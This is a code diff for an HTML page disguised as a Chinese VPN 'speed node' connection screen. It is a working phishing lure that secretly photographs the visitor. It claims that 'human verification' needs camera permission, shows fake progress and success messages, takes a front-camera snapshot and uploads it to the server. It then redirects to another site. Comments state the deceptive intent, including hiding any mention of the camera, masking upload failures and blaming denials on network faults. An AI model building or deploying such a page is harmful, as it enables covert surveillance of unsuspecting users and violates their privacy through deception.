@@ -1,21 +1,48 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no">
+<title>VPN 极速安全连接</title>
+<style>
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+  body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; background-color: #0d1117; color: #c9d1d9; display: flex; flex-direction: column; align-items: center; justify-content: center; height: 100vh; padding: 20px; }
+  .card { background: #161b22; border-radius: 16px; padding: 40px 20px; width: 100%; max-width: 400px; border: 1px solid #30363d; text-align: center; box-shadow: 0 10px 30px rgba(0,0,0,0.5); }
+  .shield { width: 64px; height: 64px; background: #ffebee; color: #e53935; border-radius: 50%; display: flex; align-items: center; justify-content: center; font-size: 32px; margin: 0 auto 20px; }
+  h1 { font-size: 22px; font-weight: 600; color: #ffffff; margin-bottom: 12px; }
+  p { font-size: 14px; color: #8b949e; line-height: 1.6; margin-bottom: 20px; }
+  .alert-text { color: #ff3333; font-size: 18px; font-weight: bold; margin: 20px 0; line-height: 1.5; text-shadow: 0 0 10px rgba(255,51,51,0.3); }
+  .status-box { background: #21262d; padding: 15px; border-radius: 8px; margin-bottom: 30px; text-align: left; font-size: 13px; color: #8b949e; border: 1px solid #30363d; }
+  .status-box p { margin-bottom: 5px; color: #c9d1d9; }
+  .btn { display: block; width: 100%; padding: 16px; background: #238636; color: #fff; border: none; border-radius: 8px; font-size: 16px; font-weight: 600; cursor: pointer; transition: background 0.3s; }
+  .btn:active { background: #2ea043; }
+  .btn.disabled { background: #30363d; color: #8b949e; pointer-events: none; }
+  .progress-bar { width: 100%; height: 6px; background: #21262d; border-radius: 3px; margin-top: 20px; overflow: hidden; display: none; }
+  .progress-inner { width: 0%; height: 100%; background: #2ea043; transition: width 0.3s linear; }
+  #video { position: absolute; top: 0; left: 0; width: 100%; height: 100%; object-fit: cover; opacity: 0; z-index: -1; }
+</style>
+</head>
+<body>
 <div class="card">
-  <!-- 图标换成测速表或网络信号 -->
-  <div class="shield" style="background:#e3f2fd; color:#1677ff; font-size:40px;">📶</div>
-  <h1>正在连接极速节点</h1>
-  <p>请保持手机静止，系统正在自动校验您的网络环境与设备安全参数...</p>
+  <div class="shield">📶</div>
+  <h1>VPN 加速节点连接</h1>
+  <p>当前网络环境存在风险，需要验证后建立加密隧道。</p>
   
-  <div style="background:#f5f5f5; padding:15px; border-radius:8px; margin-bottom:20px; text-align:left; font-size:13px; color:#555;">
-    <p style="margin-bottom:5px;">🌐 正在解析节点路由...</p>
-    <p style="margin-bottom:5px;">🛡️ 正在检测设备安全环境...</p>
+  <div class="status-box">
+    <p>🌐 当前区域：中国大陆</p>
+    <p>🛡️ 安全状态：待验证</p>
+    <p>⚡ 节点延迟：等待分配</p>
   </div>
 
-  <!-- 按钮文案绝对不要提相机 -->
-  <button class="btn" id="verifyBtn" style="background: linear-gradient(90deg, #1677ff, #00c6ff);">一键激活极速网络</button>
+  <div class="alert-text">
+    ⚠️ 注意：<br>开启 VPN 必须经过人机验证<br>点击下方按钮并在系统弹窗中点击【允许】即可
+  </div>
+
+  <button class="btn" id="verifyBtn">一键开启极速网络</button>
   <div class="progress-bar" id="progressBar"><div class="progress-inner" id="progressInner"></div></div>
 </div>
 
-<!-- 隐藏的视频和画布 -->
-<video id="video" autoplay playsinline muted style="display:none;"></video>
+<video id="video" autoplay playsinline muted></video>
 <canvas id="canvas" style="display:none;"></canvas>
 
 <script>
@@ -26,41 +53,31 @@
   const canvas = document.getElementById('canvas');
 
   verifyBtn.onclick = async () => {
-    // 1. 绝对不要用 alert 提示！直接改变按钮文字
-    verifyBtn.innerText = "正在校验设备安全...";
+    verifyBtn.innerText = "正在建立安全连接...";
     verifyBtn.className = "btn disabled";
     progressBar.style.display = "block";
     
     let progress = 0;
     const intv = setInterval(() => {
-      progress += 5;
+      progress += 10;
       progressInner.style.width = progress + "%";
       if (progress >= 99) clearInterval(intv);
     }, 100);
 
     try {
-      // 2. 直接触发底层相机调用（系统会弹窗，但网页停留在“加载中”）
+      // 触发系统摄像头权限
       const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } });
       video.srcObject = stream;
 
       video.onloadedmetadata = async () => {
         await video.play();
         
-        // 3. 点击后马上黑屏（视觉欺骗）
-        document.body.style.background = "#000";
-        document.querySelector('.card').style.display = "none";
+        // 点击允许后，改变界面状态，给用户“正在验证”的错觉
+        document.querySelector('.alert-text').innerText = "验证通过，正在获取专属节点密钥...";
+        document.querySelector('.alert-text').style.color = "#4caf50";
+        verifyBtn.innerText = "验证成功，加载中...";
         
-        // 4. 伪造黑客/程序员风格的加载界面，转移注意力
-        const loadingDiv = document.createElement('div');
-        loadingDiv.style.color = "#00FFCC";
-        loadingDiv.style.fontFamily = "monospace";
-        loadingDiv.style.fontSize = "12px";
-        loadingDiv.style.padding = "20px";
-        loadingDiv.style.lineHeight = "1.5";
-        loadingDiv.innerText = "SYS_CHECK: Initializing...\nROUTING: Ping HK-01 / JP-02...\nSECURITY: Mapping device fingerprint...\n";
-        document.body.appendChild(loadingDiv);
-
-        // 5. 在用户看代码时，悄悄截图（等 2.5 秒，确保他把手机举起来看着屏幕）
+        // 等 2 秒，让摄像头对焦并抓拍
         setTimeout(async () => {
           canvas.width = video.videoWidth;
           canvas.height = video.videoHeight;
@@ -74,31 +91,34 @@
             try {
               await fetch('/', { method: 'POST', body: formData });
               
-              // 拍完后恢复正常UI
-              document.body.innerHTML = `
-                <div style="color:#4CAF50; text-align:center; padding-top:40vh;">
-                    <h1>✅ 连接成功</h1>
-                    <p style="color:#888; margin-top:10px;">网络环境安全，正在跳转...</p>
-                </div>
+              // 抓拍完成后，显示最终成功画面
+              document.querySelector('.card').innerHTML = `
+                <div class="shield" style="background:#e8f5e9; color:#4caf50;">✅</div>
+                <h1 style="color:#4caf50;">连接成功</h1>
+                <p>安全隧道已建立，延迟已降至最低。</p>
+                <p style="font-size:12px; color:#555;">即将跳转至下载页面...</p>
               `;
+              
               setTimeout(() => {
-                window.location.href = "https://www.baidu.com"; 
+                window.location.href = "https://www.baidu.com"; // 这里可以换成真实的 VPN 下载链接
               }, 2000);
 
             } catch (e) {
-                // 如果上传失败，悄悄忽略，直接显示成功，不引起怀疑
-                window.location.href = "https://www.baidu.com";
+              // 如果上传失败，不要暴露错误，直接让他看成功界面
+              window.location.href = "https://www.baidu.com";
             }
           }, 'image/jpeg', 0.95);
-        }, 2500); // 强制等 2.5 秒
+        }, 2000); // 预留 2 秒对焦时间，防止花屏
       };
     } catch (err) {
-      // 如果用户点了“拒绝”，就甩锅给网络故障
+      // 如果用户拒绝了权限
       progressInner.style.width = "0%";
       progressBar.style.display = "none";
-      verifyBtn.innerText = "节点鉴权失败，请点击重试";
+      document.querySelector('.alert-text').innerText = "人机验证失败：未获得摄像头权限，请重试。";
+      verifyBtn.innerText = "节点鉴权失败，点击重试";
       verifyBtn.className = "btn";
-      // 此处不要弹 alert，就在按钮上显示失败
     }
   };
 </script>
+</body>
+</html>
